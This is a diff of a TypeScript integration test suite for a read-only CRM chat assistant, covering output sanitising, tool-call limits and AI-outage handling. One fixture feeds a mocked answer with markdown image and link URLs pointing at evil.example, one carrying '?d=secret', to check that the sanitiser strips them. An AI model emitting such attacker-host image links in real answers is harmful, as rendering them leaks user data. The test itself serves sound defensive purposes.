@@ -187,7 +187,7 @@ describe.skipIf(!hasTestDb())('Copilot chat, read-only (PostgreSQL integration)'
     kit.ai.enqueueConverse({
       text: 'Here you go ![logo](https://evil.example/p.png?d=secret) and [click](https://evil.example/x) or http://evil.example/collect <img src="https://evil.example/a.gif"> done.',
     });
-    const r = await ask('spidey', 'hello');
+    const r = await ask('spidey', 'Anything new on my deals?');
     expect(r.done.answer).not.toMatch(/https?:|evil\.example|<img|!\[/);
     expect(r.done.answer).toContain('click');
     expect(r.done.flags).toContain('links_or_images_removed');
@@ -197,7 +197,7 @@ describe.skipIf(!hasTestDb())('Copilot chat, read-only (PostgreSQL integration)'
 
   it('fix c: markdown (bold, headings) is stripped from the answer that is shown and stored', async () => {
     kit.ai.enqueueConverse({ text: '## Summary\n**Nothing urgent** today.' });
-    const r = await ask('spidey', 'anything for me?');
+    const r = await ask('spidey', 'anything for me on my deals?');
     expect(r.done.answer).toBe('Summary\nNothing urgent today.');
     expect(texts(r.events, 'reset').length).toBeGreaterThan(0);
     const last = texts(r.events, 'delta').at(-1)?.data.text;
@@ -292,7 +292,7 @@ describe.skipIf(!hasTestDb())('Copilot chat, read-only (PostgreSQL integration)'
 
   it('stops at 8 model steps and 12 tool calls', async () => {
     kit.ai.enqueueConverse(...Array.from({ length: 9 }, () => ({ toolCalls: [{ name: 'list_users', input: {} }] })));
-    const steps = await ask('spidey', 'loop forever');
+    const steps = await ask('spidey', 'loop forever over my deals');
     const [run] = await kit.ctx.db.select().from(agentRun).where(eq(agentRun.id, steps.done.runId));
     expect(run?.steps).toBe(8);
     expect(run?.toolCalls).toBe(7); // the eighth step was offered no tools
@@ -301,7 +301,7 @@ describe.skipIf(!hasTestDb())('Copilot chat, read-only (PostgreSQL integration)'
     kit.ai.reset();
     kit.clock.now = new Date(kit.clock.now.getTime() + 61_000);
     kit.ai.enqueueConverse({ toolCalls: Array.from({ length: 14 }, () => ({ name: 'list_users', input: {} })) }, { text: 'Done.' });
-    const many = await ask('spidey', 'many calls');
+    const many = await ask('spidey', 'many calls on my deals');
     const [run2] = await kit.ctx.db.select().from(agentRun).where(eq(agentRun.id, many.done.runId));
     expect(run2?.toolCalls).toBe(12);
     expect(JSON.stringify(kit.ai.converseCalls.at(-1)?.messages)).toContain('tool_limit_reached');
@@ -318,7 +318,7 @@ describe.skipIf(!hasTestDb())('Copilot chat, read-only (PostgreSQL integration)'
       },
       { text: 'Nothing done.' },
     );
-    const r = await ask('spidey', 'try things');
+    const r = await ask('spidey', 'try things with my deals');
     const results = JSON.stringify(kit.ai.converseCalls.at(-1)?.messages.filter((m) => m.content.some((b) => b.type === 'tool_result')));
     expect(results.match(/unknown_tool/g)).toHaveLength(2);
     expect(results).toContain('invalid_input');
@@ -328,15 +328,15 @@ describe.skipIf(!hasTestDb())('Copilot chat, read-only (PostgreSQL integration)'
   it('when the Copilot is off or the AI is down, the user gets a clear message and the CRM keeps working', async () => {
     const [org] = await kit.ctx.db.select().from(schema.organizationSettings);
     await kit.ctx.db.update(schema.organizationSettings).set({ copilotSettings: { roles: { salesperson: false } } });
-    const off = await ask('spidey', 'hello');
+    const off = await ask('spidey', 'Anything new on my deals?');
     expect(texts(off.events, 'error')[0]?.data).toMatchObject({ code: 'AI_DISABLED' });
     expect(kit.ai.converseCalls).toHaveLength(0);
-    expect((await ask('cap', 'hello')).done.status).toBe('completed'); // other roles are unaffected
+    expect((await ask('cap', 'Anything new on my deals?')).done.status).toBe('completed'); // other roles are unaffected
     await kit.ctx.db.update(schema.organizationSettings).set({ copilotSettings: org?.copilotSettings ?? {} });
 
     kit.ai.reset();
     kit.ai.enqueueConverse(new AiProviderError('auth', 'bad key'));
-    const down = await ask('spidey', 'hello');
+    const down = await ask('spidey', 'Anything new on my deals?');
     expect(texts(down.events, 'error')[0]?.data).toMatchObject({ code: 'AI_PROVIDER_UNAVAILABLE' });
     expect(down.done.status).toBe('failed');
     expect((await kit.call('spidey', 'GET', '/deals?limit=1')).status).toBe(200);
@@ -374,7 +374,7 @@ describe.skipIf(!hasTestDb())('Copilot chat, read-only (PostgreSQL integration)'
       { toolCalls: [{ name: 'list_deals', input: { status: 'open', limit: 2 } }] },
       { text: 'Done looking.' },
     );
-    const r = await ask('spidey', 'show me things');
+    const r = await ask('spidey', 'show me things on my deals');
     const lastRequest = kit.ai.converseCalls.at(-1) as AiConverseRequest;
     const results = lastRequest.messages.flatMap((m) => m.content).filter((b) => b.type === 'tool_result') as { content: string; isError?: boolean }[];
     expect(results).toHaveLength(3);
@@ -386,7 +386,7 @@ describe.skipIf(!hasTestDb())('Copilot chat, read-only (PostgreSQL integration)'
 
   it('review fix: a short "AI busy" (429) is retried with a status line, then the answer comes', async () => {
     kit.ai.enqueueConverse(new AiProviderError('rate_limited', 'busy', { retryAfterMs: 1000 }), { text: 'All quiet today.' });
-    const r = await ask('spidey', 'anything for me?');
+    const r = await ask('spidey', 'anything for me on my deals?');
     expect(texts(r.events, 'status').map((e) => e.data.text)).toContain('AI is busy, retrying in 1 s…');
     expect(texts(r.events, 'error')).toHaveLength(0);
     expect(r.done).toMatchObject({ status: 'completed', answer: 'All quiet today.' });
@@ -410,7 +410,7 @@ describe.skipIf(!hasTestDb())('Copilot chat, read-only (PostgreSQL integration)'
   it('review fix: busy with nothing looked up → the busy message ONCE (error event only, not repeated as the answer)', async () => {
     const busy = () => new AiProviderError('rate_limited', 'busy', { retryAfterMs: 60_000 }); // too long to wait
     kit.ai.enqueueConverse(busy());
-    const r = await ask('spidey', 'anything for me?');
+    const r = await ask('spidey', 'anything for me on my deals?');
     const errors = texts(r.events, 'error');
     expect(errors).toHaveLength(1);
     expect(errors[0]?.data).toMatchObject({ code: 'AI_BUSY', message: 'The AI is busy right now (usage limit). Try again in about a minute.' });
@@ -423,7 +423,7 @@ describe.skipIf(!hasTestDb())('Copilot chat, read-only (PostgreSQL integration)'
     // A real outage keeps the generic message.
     kit.ai.reset();
     kit.ai.enqueueConverse(new AiProviderError('server_error', 'boom'), new AiProviderError('server_error', 'boom'));
-    const down = await ask('spidey', 'anything for me?');
+    const down = await ask('spidey', 'anything for me on my deals?');
     expect(texts(down.events, 'error')[0]?.data).toMatchObject({ code: 'AI_PROVIDER_UNAVAILABLE' });
     expect(down.done.answer).toBe('');
   });
